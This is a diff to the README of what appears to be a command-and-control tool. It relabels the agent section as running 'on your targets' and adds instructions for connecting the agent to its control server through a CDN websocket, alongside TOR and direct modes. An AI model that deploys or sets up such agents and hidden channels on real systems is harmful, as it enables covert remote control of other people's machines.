@@ -6,7 +6,7 @@
     * [Direct connection](#direct-connection)
     * [TOR](#tor)
     * [CDN](#cdn)
-* [Agent](#agent)
+* [Agent (runs on your targets)](#agent-runs-on-your-targets)
     * [Direct connection](#direct-connection-1)
     * [TOR](#tor-1)
     * [CDN](#cdn-1)
@@ -109,7 +109,7 @@ To run CC server with CDN support enabled:
 ./cc -cdn2proxy 9000 # 9000 is the listening port of websocket server
 ```
 
-## Agent
+## Agent (runs on your targets)
 
 ### Direct connection
 
@@ -140,3 +140,9 @@ To run agent, you have to run TOR proxy first, I have a [static tor binary](http
 On your target, run `./agent`, it will automatically use TOR proxy (`socks5://127.0.0.1:9050`)
 
 ### CDN
+
+Same build proccess, use your domain name as CC IP, to use it:
+
+```bash
+./agent -cdnproxy "wss://example.com/path/to/websocket/server"
+```
